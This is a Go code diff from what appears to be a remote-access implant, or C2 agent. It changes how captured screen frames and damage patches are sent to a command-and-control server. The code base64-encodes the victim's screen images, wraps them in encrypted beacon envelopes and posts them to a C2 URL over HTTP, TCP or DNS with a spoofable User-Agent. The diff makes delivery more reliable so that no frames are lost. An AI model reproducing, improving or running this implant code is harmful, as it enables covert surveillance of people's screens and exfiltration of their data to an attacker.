@@ -62,45 +62,72 @@ func screenFrameHash(data []byte) string {
 	return fmt.Sprintf("%d:%x:%x", len(data), data[:256], data[len(data)-256:])
 }
 
-func sendScreenFrame(data []byte) {
+func sendScreenFrame(data []byte) bool {
 	// Dirty-rect lite: skip identical frames (static desktop) — saves 80% bandwidth
 	h := screenFrameHash(data)
 	if h == lastScreenFrameHash {
-		return
+		// Nothing new reached the wire, but the caller's baseline is still
+		// valid: the frame it produced is already on the client.
+		return true
 	}
 	lastScreenFrameHash = h
+	return sendScreenPayload(data, "/api/v1/screen_frame")
+}
+
+// sendScreenPatch delivers one damage rectangle. The rect travels in the
+// envelope so the console can composite it onto the last full frame instead of
+// repainting the whole stage.
+func sendScreenPatch(data []byte, rect tileRect) bool {
+	meta := fmt.Sprintf("%d,%d,%d,%d", rect.X, rect.Y, rect.W, rect.H)
+	return sendScreenPayloadWithMeta(data, "/api/v1/screen_frame", meta)
+}
+
+// sendScreenPayload is the shared transport dispatch for screen frames. It
+// reports whether the server accepted the message: the old version returned
+// nothing, so a failed send looked exactly like a delivered one and the stream
+// loop advanced its damage baseline over pixels the console never received.
+func sendScreenPayload(data []byte, path string) bool {
+	return sendScreenPayloadWithMeta(data, path, "")
+}
+
+func sendScreenPayloadWithMeta(data []byte, path, meta string) bool {
 	b64 := base64.StdEncoding.EncodeToString(data)
-	req := newQuickBeaconRequest([]TaskResult{{
-		Type:   "screen_frame",
-		Output: b64,
-	}})
+	r := TaskResult{Type: "screen_frame", Output: b64}
+	if meta != "" {
+		// Reuse the filename field: it is a short string the server forwards
+		// verbatim and the protocol already carries it.
+		r.Filename = meta
+	}
+	req := newQuickBeaconRequest([]TaskResult{r})
 	body, _ := encodeBeacon(req)
 	sendBody, kind, _, ok := buildBeaconEnvelope(body)
 	if !ok || kind != agentFrameEncrypted {
-		return
+		return false
 	}
 	switch getProtocol() {
 	case "tcp":
-		sendTCPBeacon(sendBody)
+		return sendTCPBeacon(sendBody) != nil
 	case "dns":
-		sendDNSBeacon(sendBody)
+		return sendDNSBeacon(sendBody) != nil
 	default:
 		screenURL := c2URLAtIndex(int(currentC2Idx.Load()))
 		if !strings.HasPrefix(screenURL, "http://") && !strings.HasPrefix(screenURL, "https://") {
 			screenURL = "http://" + screenURL
 		}
-		httpReq, err := http.NewRequest("POST", screenURL+"/api/v1/screen_frame", bytes.NewReader(sendBody))
+		httpReq, err := http.NewRequest("POST", screenURL+path, bytes.NewReader(sendBody))
 		if err != nil {
-			return
+			return false
 		}
 		httpReq.Header.Set("Content-Type", "application/json")
 		httpReq.Header.Set("User-Agent", getActiveUserAgentFromConfig())
 		resp, err := client.Do(httpReq)
-		if err == nil {
-			// Drain for conn reuse; a read error here is normal peer behavior.
-			_, _ = io.Copy(io.Discard, resp.Body)
-			resp.Body.Close()
+		if err != nil {
+			return false
 		}
+		// Drain for conn reuse; a read error here is normal peer behavior.
+		_, _ = io.Copy(io.Discard, resp.Body)
+		resp.Body.Close()
+		return resp.StatusCode >= 200 && resp.StatusCode < 300
 	}
 }
 
